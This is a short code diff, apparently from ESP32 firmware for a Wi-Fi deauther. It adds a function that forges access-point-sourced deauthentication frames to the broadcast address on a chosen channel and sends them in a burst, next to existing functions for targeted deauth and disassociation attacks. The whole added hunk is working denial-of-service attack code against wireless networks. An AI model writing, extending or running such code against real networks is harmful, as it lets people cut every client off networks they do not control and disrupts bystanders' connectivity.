@@ -330,6 +330,21 @@ void sendDeauthFrames(const uint8_t *frame, int size) {
     }
 }
 
+int deauthBroadcastBurst(const uint8_t *bssid, uint8_t channel, uint8_t reason, int frames) {
+    if (bssid == nullptr || frames <= 0) return 0;
+    static const uint8_t broadcast_mac[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    uint8_t frame[26];
+    // source and BSSID are the AP itself, dest is broadcast, reason is fixed
+    buildOptimizedDeauthFrame(frame, broadcast_mac, bssid, bssid, reason, false);
+    esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    vTaskDelay(pdMS_TO_TICKS(5));
+    int sent = 0;
+    for (int i = 0; i < frames; i++) {
+        if (wifiRawTx(WIFI_IF_STA, frame, sizeof(frame)) == ESP_OK) sent++;
+    }
+    return sent;
+}
+
 void sendDeauthToAP(APInfo &ap, const uint8_t *targetMAC, int &total_frames) {
     uint8_t deauth_ap_to_sta[26];
     uint8_t disassoc_ap_to_sta[26];
